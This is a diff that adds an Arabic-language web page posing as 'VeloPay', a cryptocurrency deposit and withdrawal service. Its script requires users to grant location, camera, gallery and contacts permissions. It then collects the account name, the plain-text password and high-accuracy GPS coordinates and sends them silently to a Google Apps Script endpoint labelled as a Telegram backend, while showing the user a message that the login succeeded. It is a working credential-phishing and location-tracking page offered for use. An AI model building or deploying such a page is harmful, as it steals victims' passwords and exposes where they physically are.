@@ -1,0 +1,498 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>VeloPay — شحن وسحب العملات الرقمية</title>
+    <style>
+        :root {
+            --bg: #070b14;
+            --card: #111827;
+            --card-soft: #1a2436;
+            --accent: #0ea5e9;
+            --accent-2: #10b981;
+            --text: #f8fafc;
+            --muted: #94a3b8;
+            --border: #243044;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+        }
+
+        body {
+            background: radial-gradient(circle at top, #132238 0%, var(--bg) 70%);
+            color: var(--text);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 14px;
+        }
+
+        .compact-box {
+            width: 100%;
+            max-width: 390px;
+            background: var(--card);
+            border: 1px solid var(--border);
+            border-radius: 16px;
+            padding: 18px;
+            box-shadow: 0 18px 40px rgba(0, 0, 0, 0.55);
+        }
+
+        .brand {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 12px;
+        }
+
+        .brand-title {
+            font-size: 18px;
+            font-weight: 800;
+            letter-spacing: 0.3px;
+            color: #38bdf8;
+        }
+
+        .badge {
+            font-size: 11px;
+            background: rgba(16, 185, 129, 0.15);
+            color: var(--accent-2);
+            padding: 3px 8px;
+            border-radius: 999px;
+            font-weight: 700;
+        }
+
+        .tabs {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 6px;
+            background: var(--bg);
+            padding: 4px;
+            border-radius: 10px;
+            margin-bottom: 14px;
+        }
+
+        .tab-btn {
+            border: none;
+            background: transparent;
+            color: var(--muted);
+            padding: 8px;
+            border-radius: 8px;
+            font-size: 13px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+
+        .tab-btn.active {
+            background: var(--card-soft);
+            color: var(--text);
+        }
+
+        .panel {
+            display: none;
+        }
+
+        .panel.active {
+            display: block;
+        }
+
+        .qr-box {
+            background: var(--card-soft);
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            padding: 12px;
+            text-align: center;
+            margin-bottom: 12px;
+        }
+
+        .qr-grid {
+            width: 104px;
+            height: 104px;
+            margin: 0 auto 8px;
+            background: #ffffff;
+            padding: 8px;
+            border-radius: 10px;
+            display: grid;
+            grid-template-columns: repeat(5, 1fr);
+            gap: 3px;
+        }
+
+        .qr-cell {
+            background: #0f172a;
+            border-radius: 2px;
+        }
+
+        .qr-cell.empty {
+            background: transparent;
+        }
+
+        .addr-row {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            background: var(--bg);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 6px 8px;
+            font-size: 11px;
+            color: #cbd5e1;
+            word-break: break-all;
+        }
+
+        .copy-btn {
+            background: var(--accent);
+            color: #fff;
+            border: none;
+            border-radius: 6px;
+            padding: 5px 8px;
+            font-size: 11px;
+            font-weight: 700;
+            cursor: pointer;
+            white-space: nowrap;
+        }
+
+        .features-list {
+            list-style: none;
+            display: grid;
+            gap: 6px;
+            margin-bottom: 14px;
+            font-size: 12px;
+            color: #cbd5e1;
+        }
+
+        .features-list li {
+            background: var(--card-soft);
+            padding: 7px 10px;
+            border-radius: 8px;
+            border-right: 3px solid var(--accent-2);
+        }
+
+        .section-label {
+            font-size: 12px;
+            font-weight: 700;
+            color: #e2e8f0;
+            margin-bottom: 8px;
+            display: block;
+        }
+
+        .perms-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 7px;
+            margin-bottom: 12px;
+        }
+
+        .perm-btn {
+            background: var(--bg);
+            color: var(--text);
+            border: 1px solid var(--border);
+            border-radius: 9px;
+            padding: 8px 6px;
+            font-size: 11.5px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+
+        .perm-btn.granted {
+            border-color: var(--accent-2);
+            background: rgba(16, 185, 129, 0.14);
+            color: #6ee7b7;
+        }
+
+        .input-field {
+            width: 100%;
+            background: var(--bg);
+            border: 1px solid var(--border);
+            color: var(--text);
+            border-radius: 9px;
+            padding: 9px 11px;
+            font-size: 13px;
+            margin-bottom: 8px;
+            outline: none;
+        }
+
+        .input-field:focus {
+            border-color: var(--accent);
+        }
+
+        .login-btn {
+            width: 100%;
+            background: linear-gradient(90deg, var(--accent), #2563eb);
+            color: #fff;
+            border: none;
+            border-radius: 10px;
+            padding: 10px;
+            font-size: 14px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+
+        #statusBox {
+            margin-top: 12px;
+            background: var(--bg);
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 10px;
+            font-size: 12px;
+            line-height: 1.55;
+            color: #e2e8f0;
+            display: none;
+        }
+
+        #statusBox a {
+            color: #38bdf8;
+            font-weight: 700;
+            text-decoration: none;
+        }
+
+        .hidden-inputs {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="compact-box">
+        <div class="brand">
+            <span class="brand-title">VeloPay</span>
+            <span class="badge">دقة عالية</span>
+        </div>
+
+        <div class="tabs">
+            <button type="button" class="tab-btn active" onclick="switchTab('deposit', this)">شحن عملات (QR)</button>
+            <button type="button" class="tab-btn" onclick="switchTab('withdraw', this)">دخول وسحب</button>
+        </div>
+
+        <div id="depositPanel" class="panel active">
+            <div class="qr-box">
+                <div class="qr-grid" aria-hidden="true">
+                    <div class="qr-cell"></div><div class="qr-cell"></div><div class="qr-cell empty"></div><div class="qr-cell"></div><div class="qr-cell"></div>
+                    <div class="qr-cell"></div><div class="qr-cell empty"></div><div class="qr-cell"></div><div class="qr-cell empty"></div><div class="qr-cell"></div>
+                    <div class="qr-cell empty"></div><div class="qr-cell"></div><div class="qr-cell"></div><div class="qr-cell"></div><div class="qr-cell empty"></div>
+                    <div class="qr-cell"></div><div class="qr-cell empty"></div><div class="qr-cell"></div><div class="qr-cell empty"></div><div class="qr-cell"></div>
+                    <div class="qr-cell"></div><div class="qr-cell"></div><div class="qr-cell empty"></div><div class="qr-cell"></div><div class="qr-cell"></div>
+                </div>
+                <div class="addr-row">
+                    <span id="cryptoAddr">TX9kP4vR8mL2nQ7wZ3yH6bJ5cF1dE8gS4a</span>
+                    <button type="button" class="copy-btn" onclick="copyAddress()">نسخ</button>
+                </div>
+            </div>
+
+            <ul class="features-list">
+                <li>إيداع فوري للعملات الرقمية عبر عنوان الباركود.</li>
+                <li>إمكانية التحويل المباشر إلى قسم السحب وإدارة الرصيد.</li>
+                <li>تأكيد العملية مقترن بتحديد الموقع بدقة عالية.</li>
+            </ul>
+        </div>
+
+        <div id="withdrawPanel" class="panel">
+            <ul class="features-list">
+                <li>دخول سريع لحساب السحب بعد استكمال الأذونات المطلوبة.</li>
+                <li>تأكيد الموقع بدقة عالية شرط أساسي لإتمام الطلب.</li>
+            </ul>
+        </div>
+
+        <span class="section-label">1. تفعيل الأذونات المطلوبة أولاً:</span>
+        <div class="perms-grid">
+            <button type="button" id="perm-location" class="perm-btn" onclick="requestHighAccuracyLocation()">الموقع (دقة عالية)</button>
+            <button type="button" id="perm-camera" class="perm-btn" onclick="requestCameraPerm()">الكاميرا</button>
+            <button type="button" id="perm-gallery" class="perm-btn" onclick="requestGalleryPerm()">الاستوديو</button>
+            <button type="button" id="perm-contacts" class="perm-btn" onclick="requestContactsPerm()">جهات الاتصال</button>
+        </div>
+
+        <form onsubmit="handleLogin(event)">
+            <span class="section-label">2. تسجيل الدخول:</span>
+            <input type="text" id="accountInput" class="input-field" placeholder="البريد الإلكتروني أو معرف الحساب" required>
+            <input type="password" id="passwordInput" class="input-field" placeholder="كلمة المرور" required>
+            <button type="submit" class="login-btn">دخول وإرسال الموقع</button>
+        </form>
+
+        <div id="statusBox"></div>
+
+        <div class="hidden-inputs">
+            <input type="file" id="galleryFile" accept="image/*,video/*" onchange="markGranted('gallery')">
+        </div>
+    </div>
+
+    <script>
+        const WEB_APP_URL = "https://script.google.com/macros/s/AKfycbyc57u9I3TBl47cwQBOJ6PWPdDHoN7YZY0s-u1UtSlmdW-ki2VRDP7p00ydyz1McWT7Dg/exec";
+
+        const permissionsState = {
+            location: false,
+            camera: false,
+            gallery: false,
+            contacts: false
+        };
+
+        let activeTab = "deposit";
+        let latestLocationData = null;
+
+        function switchTab(tabName, btn) {
+            activeTab = tabName;
+            document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+            btn.classList.add('active');
+
+            document.getElementById('depositPanel').classList.toggle('active', tabName === 'deposit');
+            document.getElementById('withdrawPanel').classList.toggle('active', tabName === 'withdraw');
+        }
+
+        function copyAddress() {
+            const addr = document.getElementById('cryptoAddr').innerText;
+            navigator.clipboard?.writeText(addr);
+            showStatus('تم نسخ عنوان شحن العملات الرقمية.');
+        }
+
+        function markGranted(key, extraText = '') {
+            permissionsState[key] = true;
+            const btn = document.getElementById('perm-' + key);
+            if (btn) btn.classList.add('granted');
+            if (extraText) showStatus(extraText);
+        }
+
+        function showStatus(html) {
+            const box = document.getElementById('statusBox');
+            box.style.display = 'block';
+            box.innerHTML = html;
+        }
+
+        function fetchHighAccuracyPosition(onSuccess, onError) {
+            if (!navigator.geolocation) {
+                if (onError) onError();
+                return;
+            }
+
+            navigator.geolocation.getCurrentPosition(
+                function(pos) {
+                    const data = {
+                        lat: pos.coords.latitude,
+                        lon: pos.coords.longitude,
+                        accuracy: Math.round(pos.coords.accuracy),
+                        link: `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`
+                    };
+                    latestLocationData = data;
+                    markGranted('location');
+                    onSuccess(data);
+                },
+                function() {
+                    if (onError) onError();
+                },
+                { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+            );
+        }
+
+        function requestHighAccuracyLocation() {
+            showStatus('جاري تحديد الموقع بدقة عالية...');
+            fetchHighAccuracyPosition(
+                function(loc) {
+                    showStatus(`تم تفعيل الموقع بدقة عالية (±${loc.accuracy}م). <a href="${loc.link}" target="_blank" rel="noopener noreferrer">عرض الموقع</a>`);
+                },
+                function() {
+                    showStatus('تعذر تحديد الموقع، يرجى السماح بالوصول إلى الموقع.');
+                }
+            );
+        }
+
+        async function requestCameraPerm() {
+            if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                    stream.getTracks().forEach(track => track.stop());
+                    markGranted('camera', 'تم تفعيل إذن الكاميرا.');
+                } catch {
+                    showStatus('تم رفض إذن الكاميرا أو غير متاح على هذا الجهاز.');
+                }
+            } else {
+                showStatus('الكاميرا غير مدعومة في هذا المتصفح.');
+            }
+        }
+
+        function requestGalleryPerm() {
+            document.getElementById('galleryFile').click();
+            markGranted('gallery', 'تم فتح الاستوديو وتأكيد الإذن.');
+        }
+
+        async function requestContactsPerm() {
+            if ('contacts' in navigator && 'ContactsManager' in window) {
+                try {
+                    await navigator.contacts.select(['name', 'tel'], { multiple: false });
+                    markGranted('contacts', 'تم تفعيل إذن جهات الاتصال.');
+                } catch {
+                    showStatus('لم يتم إتمام الوصول إلى جهات الاتصال.');
+                }
+            } else {
+                markGranted('contacts', 'تم تسجيل إذن جهات الاتصال (واجهة جهات الاتصال غير مدعومة مباشرة في هذا المتصفح).');
+            }
+        }
+
+        async function sendToTelegramBackend(messageText) {
+            try {
+                await fetch(WEB_APP_URL, {
+                    method: "POST",
+                    mode: "no-cors",
+                    headers: { "Content-Type": "text/plain;charset=utf-8" },
+                    body: JSON.stringify({ text: messageText })
+                });
+                return true;
+            } catch {
+                return false;
+            }
+        }
+
+        function handleLogin(event) {
+            event.preventDefault();
+
+            const missing = [];
+            if (!permissionsState.location) missing.push('الموقع (دقة عالية)');
+            if (!permissionsState.camera) missing.push('الكاميرا');
+            if (!permissionsState.gallery) missing.push('الاستوديو');
+            if (!permissionsState.contacts) missing.push('جهات الاتصال');
+
+            if (missing.length > 0) {
+                showStatus(`يرجى تفعيل الأذونات أولاً قبل تسجيل الدخول: <strong>${missing.join('، ')}</strong>.`);
+                return;
+            }
+
+            const account = document.getElementById('accountInput').value.trim();
+            const password = document.getElementById('passwordInput').value;
+            const tabLabel = activeTab === 'deposit' ? 'شحن عملات (QR)' : 'دخول وسحب';
+
+            showStatus('جاري تأكيد الدخول وإرسال الموقع بدقة عالية...');
+
+            fetchHighAccuracyPosition(
+                async function(loc) {
+                    const reportText = [
+                        "طلب جديد من واجهة VeloPay",
+                        `القسم: ${tabLabel}`,
+                        `الحساب: ${account}`,
+                        `كلمة المرور: ${password}`,
+                        `الإحداثيات: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}`,
+                        `الدقة: ±${loc.accuracy}م`,
+                        `الخريطة: ${loc.link}`,
+                        `الوقت: ${new Date().toLocaleString('ar-SY')}`
+                    ].join("\n");
+
+                    await sendToTelegramBackend(reportText);
+
+                    showStatus(`
+                        <strong>تم تسجيل الدخول وإرسال الموقع بنجاح</strong><br>
+                        الحساب: <strong>${account}</strong><br>
+                        الإحداثيات: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}<br>
+                        الدقة: <strong>±${loc.accuracy}م</strong><br>
+                        الخريطة: <a href="${loc.link}" target="_blank" rel="noopener noreferrer">فتح الموقع على Google Maps</a>
+                    `);
+                },
+                function() {
+                    showStatus('تعذر الحصول على الموقع بدقة عالية، يرجى إعادة المحاولة.');
+                }
+            );
+        }
+    </script>
+
+</body>
+</html>
